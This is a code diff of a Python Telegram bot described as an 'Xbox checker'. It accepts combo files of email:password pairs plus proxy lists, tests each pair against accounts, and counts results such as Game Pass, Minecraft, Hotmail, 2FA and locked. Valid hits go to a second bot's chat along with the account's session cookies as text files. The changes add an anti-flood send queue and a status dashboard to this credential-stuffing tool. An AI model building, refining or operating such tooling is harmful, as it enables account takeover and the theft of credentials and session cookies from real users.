@@ -1,8 +1,9 @@
 # bot.py
 import asyncio, io, random, time, logging, traceback
 from typing import List
+from datetime import datetime
 
-from telegram import Bot, Update, InputFile
+from telegram import Bot, Update
 from telegram.constants import ParseMode
 from telegram.error import RetryAfter, TelegramError
 from telegram.ext import (Application, ApplicationBuilder, CommandHandler,
@@ -21,11 +22,15 @@ log = logging.getLogger("xbox-bot")
 file_queue: asyncio.Queue = asyncio.Queue(maxsize=config.STACK_LIMIT)
 stats_lock = asyncio.Lock()
 stats = {
-    "files_received": 0, "files_checked": 0, "files_rejected": 0,
-    "combos_checked": 0, "hits": 0, "started_at": time.time(),
+    "started_at": time.time(),
+    "files_received": 0, 
+    "files_checked": 0, 
+    "files_rejected": 0,
+    "combos_checked": 0, 
+    "hits": 0,
+    "active_workers": 0,
+    "counts": {"GP": 0, "MC": 0, "GS": 0, "XB": 0, "HM": 0, "BAD": 0, "2FA": 0, "LOCK": 0, "ERR": 0}
 }
-monitor_buf: List[str] = []
-monitor_lock = asyncio.Lock()
 
 # --- PROXY STORAGE ---
 proxies: List[str] = []
@@ -56,22 +61,45 @@ def load_proxies_from_text(text):
 # --- BOT 2 (FORWARDER) ---
 bot2 = Bot(token=config.FORWARD_TOKEN, request=HTTPXRequest(connection_pool_size=10))
 
-# --- TG Send Helpers ---
+# --- SINGLE-THREADED SEND QUEUE (ANTI-FLOOD) ---
+send_queue: asyncio.Queue = asyncio.Queue()
 
-async def _send(bot_app: Application, chat_id: int, text: str) -> None:
-    for attempt in range(config.SEND_RETRY_MAX):
+async def sender_worker(bot_app: Application):
+    while True:
         try:
-            await asyncio.sleep(random.uniform(*config.SEND_JITTER))
-            await bot_app.bot.send_message(
-                chat_id=chat_id, text=text, parse_mode=ParseMode.HTML,
-                disable_web_page_preview=True,
-            )
+            item = await send_queue.get()
+            bot_type, chat_id, text, doc_bytes, fname = item
+        except asyncio.CancelledError:
             return
+
+        try:
+            if bot_type == 1:
+                if doc_bytes:
+                    await bot_app.bot.send_document(chat_id=chat_id, document=doc_bytes, filename=fname, caption=text)
+                else:
+                    await bot_app.bot.send_message(chat_id=chat_id, text=text, parse_mode=ParseMode.HTML, disable_web_page_preview=True)
+            else:
+                if doc_bytes:
+                    await bot2.send_document(chat_id=chat_id, document=doc_bytes, filename=fname, caption=text)
+                else:
+                    await bot2.send_message(chat_id=chat_id, text=text, parse_mode=ParseMode.HTML, disable_web_page_preview=True)
+            
+            # 3 seconds per message = 20 msgs/min. Safe from flood.
+            await asyncio.sleep(3.0)
+            
         except RetryAfter as e:
-            wait = int(getattr(e, "retry_after", 5)) + 1
+            wait = int(getattr(e, "retry_after", 5)) + 2
+            log.warning(f"FLOOD BLOCK. Sleeping {wait}s. Queue size: {send_queue.qsize()}")
             await asyncio.sleep(wait)
-        except TelegramError:
-            await asyncio.sleep(2 * (attempt + 1))
+            await send_queue.put(item) # retry
+        except TelegramError as e:
+            log.error(f"Send failed: {e}")
+        except Exception as e:
+            log.error(f"Sender error: {e}")
+        finally:
+            send_queue.task_done()
+
+# --- TG Helpers ---
 
 def build_capture(num, email, password, data):
     lines = [
@@ -104,50 +132,15 @@ async def forward_hit(email: str, password: str, kind: str, data: dict):
     hit_counter += 1
     hit_text = build_capture(hit_counter, email, password, data)
     
-    # 1. Send text hit
-    for attempt in range(config.SEND_RETRY_MAX):
-        try:
-            await asyncio.sleep(random.uniform(*config.SEND_JITTER))
-            await bot2.send_message(
-                chat_id=config.FORWARD_CHAT, 
-                text=f"<pre>{hit_text}</pre>", 
-                parse_mode=ParseMode.HTML,
-                disable_web_page_preview=True,
-            )
-            break
-        except RetryAfter as e:
-            wait = int(getattr(e, "retry_after", 5)) + 1
-            await asyncio.sleep(wait)
-        except TelegramError:
-            await asyncio.sleep(2 * (attempt + 1))
+    # Queue text hit
+    await send_queue.put((2, config.FORWARD_CHAT, f"<pre>{hit_text}</pre>", None, None))
 
-    # 2. Send cookie .txt file
+    # Queue cookie file
     cookies_json = data.get("cookies")
     if cookies_json:
         file_bytes = io.BytesIO(cookies_json.encode('utf-8'))
         file_bytes.name = f"cookies_{email.split('@')[0]}.txt"
-        for attempt in range(config.SEND_RETRY_MAX):
-            try:
-                await asyncio.sleep(random.uniform(*config.SEND_JITTER))
-                await bot2.send_document(
-                    chat_id=config.FORWARD_CHAT,
-                    document=file_bytes,
-                    filename=file_bytes.name,
-                    caption=f"Cookies for {email}"
-                )
-                break
-            except RetryAfter as e:
-                wait = int(getattr(e, "retry_after", 5)) + 1
-                await asyncio.sleep(wait)
-            except TelegramError:
-                await asyncio.sleep(2 * (attempt + 1))
-
-async def push_monitor(line: str, bot_app: Application):
-    async with monitor_lock:
-        monitor_buf.append(line)
-        if len(monitor_buf) >= config.BATCH_LINES:
-            chunk = "\n".join(monitor_buf); monitor_buf.clear()
-            asyncio.create_task(_send(bot_app, config.OWNER_ID, f"<pre>{chunk}</pre>"))
+        await send_queue.put((2, config.FORWARD_CHAT, f"Cookies for {email}", file_bytes, file_bytes.name))
 
 # --- Worker ---
 
@@ -162,11 +155,14 @@ async def worker(bot_app: Application, worker_id: int):
             return
 
         try:
-            await _send(bot_app, config.OWNER_ID,
-                        f"[C{worker_id}] start <b>{filename}</b> — {len(combos)} combos")
+            async with stats_lock:
+                stats["active_workers"] += 1
+                
+            await send_queue.put((1, config.OWNER_ID, f"🚀 <b>[C{worker_id}]</b> Started <code>{filename}</code> ({len(combos)} combos)", None, None))
 
             sem = asyncio.Semaphore(config.THREADS_PER_W)
             hits_this_file = 0
+            file_counts = {"GP": 0, "MC": 0, "GS": 0, "XB": 0, "HM": 0, "BAD": 0, "2FA": 0, "LOCK": 0, "ERR": 0}
 
             async def check_one(email, password):
                 nonlocal hits_this_file
@@ -183,8 +179,11 @@ async def worker(bot_app: Application, worker_id: int):
                     "gamepass": "GP", "minecraft": "MC", "gscore": "GS",
                     "valid": "XB", "hotmail": "HM", "bad": "BAD",
                     "twofa": "2FA", "locked": "LOCK", "error": "ERR",
-                }.get(kind, "?")
-                await push_monitor(f"[C{worker_id}] {short:>4} {email}:{password}", bot_app)
+                }.get(kind, "ERR")
+                
+                file_counts[short] += 1
+                async with stats_lock:
+                    stats["counts"][short] += 1
 
                 if kind in config.FORWARD_KINDS and res.get("data"):
                     await forward_hit(email, password, kind, res["data"])
@@ -199,47 +198,68 @@ async def worker(bot_app: Application, worker_id: int):
 
             async with stats_lock:
                 stats["files_checked"] += 1
-            await _send(bot_app, config.OWNER_ID,
-                        f"[C{worker_id}] done <b>{filename}</b> — hits {hits_this_file}")
+                stats["active_workers"] -= 1
+                
+            summary = (
+                f"✅ <b>[C{worker_id}] Finished {filename}</b>\n"
+                f"━━━━━━━━━━━━━━━━━━━━\n"
+                f"🎯 GamePass Hits: <b>{file_counts['GP']}</b>\n"
+                f"🧩 Minecraft: {file_counts['MC']} | 🏆 GScore: {file_counts['GS']}\n"
+                f"✅ Xbox Valid: {file_counts['XB']} | 📧 Hotmail: {file_counts['HM']}\n"
+                f"❌ Bad: {file_counts['BAD']} | 🛡️ 2FA: {file_counts['2FA']}\n"
+                f"🔒 Locked: {file_counts['LOCK']} | ⚠️ Err: {file_counts['ERR']}"
+            )
+            await send_queue.put((1, config.OWNER_ID, summary, None, None))
 
         except asyncio.CancelledError:
             return
         except Exception:
             log.exception("worker %s blew up", worker_id)
-            await _send(bot_app, config.OWNER_ID,
-                        f"[C{worker_id}] error on <b>{filename}</b>\n"
-                        f"<pre>{traceback.format_exc(limit=2)}</pre>")
+            await send_queue.put((1, config.OWNER_ID, f"❌ <b>[C{worker_id}] Error on {filename}</b>\n<pre>{traceback.format_exc(limit=2)}</pre>", None, None))
         finally:
             file_queue.task_done()
-
-async def monitor_flusher(bot_app: Application):
-    while True:
-        await asyncio.sleep(config.BATCH_SECONDS)
-        async with monitor_lock:
-            if monitor_buf:
-                chunk = "\n".join(monitor_buf); monitor_buf.clear()
-                asyncio.create_task(_send(bot_app, config.OWNER_ID, f"<pre>{chunk}</pre>"))
 
 # --- Handlers ---
 
 async def cmd_start(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if update.effective_user.id != config.OWNER_ID: return
     await update.message.reply_text(
-        "Xbox checker online.\nSend a <code>.txt</code> file of combos.\nSend a <code>.txt</code> file of proxies to load them."
+        "Xbox checker online.\nSend a <code>.txt</code> file of combos.\nSend a <code>.txt</code> file of proxies to load them.\nUse /status to view stats."
     )
 
-async def cmd_queue(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+async def cmd_status(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if update.effective_user.id != config.OWNER_ID: return
     async with stats_lock:
-        await update.message.reply_text(
-            f"Queue: {file_queue.qsize()}/{config.STACK_LIMIT}\n"
-            f"Files checked: {stats['files_checked']}\n"
-            f"Combos: {stats['combos_checked']}\n"
-            f"Hits: {stats['hits']}\n"
-            f"Rejected: {stats['files_rejected']}\n"
-            f"Workers: {config.WORKERS}\n"
-            f"Proxies loaded: {len(proxies)}"
+        uptime = int(time.time() - stats["started_at"])
+        hours = uptime // 3600
+        mins = (uptime % 3600) // 60
+        
+        msg = (
+            f"📊 <b>BOT STATUS DASHBOARD</b>\n"
+            f"━━━━━━━━━━━━━━━━━━━━\n"
+            f"⏱️ <b>Uptime:</b> {hours}h {mins}m\n"
+            f"📁 <b>Files Checked:</b> {stats['files_checked']} (Rejected: {stats['files_rejected']})\n"
+            f"🔍 <b>Combos Checked:</b> {stats['combos_checked']}\n"
+            f"🎯 <b>Total Hits:</b> {stats['hits']}\n"
+            f"━━━━━━━━━━━━━━━━━━━━\n"
+            f"⚙️ <b>System:</b>\n"
+            f"  • Queue: {file_queue.qsize()}/{config.STACK_LIMIT}\n"
+            f"  • Send Queue: {send_queue.qsize()}\n"
+            f"  • Active Workers: {stats['active_workers']}/{config.WORKERS}\n"
+            f"  • Proxies: {len(proxies)}\n"
+            f"━━━━━━━━━━━━━━━━━━━━\n"
+            f"📈 <b>Result Breakdown:</b>\n"
+            f"  • GamePass: {stats['counts']['GP']}\n"
+            f"  • Minecraft: {stats['counts']['MC']}\n"
+            f"  • GScore: {stats['counts']['GS']}\n"
+            f"  • Xbox Valid: {stats['counts']['XB']}\n"
+            f"  • Hotmail Valid: {stats['counts']['HM']}\n"
+            f"  • Bad: {stats['counts']['BAD']}\n"
+            f"  • 2FA: {stats['counts']['2FA']}\n"
+            f"  • Locked: {stats['counts']['LOCK']}\n"
+            f"  • Errors: {stats['counts']['ERR']}"
         )
+        await update.message.reply_text(msg, parse_mode=ParseMode.HTML)
 
 async def on_document(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if update.effective_user.id != config.OWNER_ID: return
@@ -295,10 +315,10 @@ async def on_text(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
 # --- Startup ---
 
 async def post_init(app: Application):
+    app.create_task(sender_worker(app))
     for i in range(1, config.WORKERS + 1):
         app.create_task(worker(app, i))
-    app.create_task(monitor_flusher(app))
-    log.info("spawned %s containers + flusher", config.WORKERS)
+    log.info("spawned sender + %s containers", config.WORKERS)
 
 def main():
     req = HTTPXRequest(connection_pool_size=64)
@@ -309,7 +329,7 @@ def main():
            .build())
 
     app.add_handler(CommandHandler("start", cmd_start))
-    app.add_handler(CommandHandler("queue", cmd_queue))
+    app.add_handler(CommandHandler("status", cmd_status))
     app.add_handler(MessageHandler(filters.Document.ALL, on_document))
     app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, on_text))
 
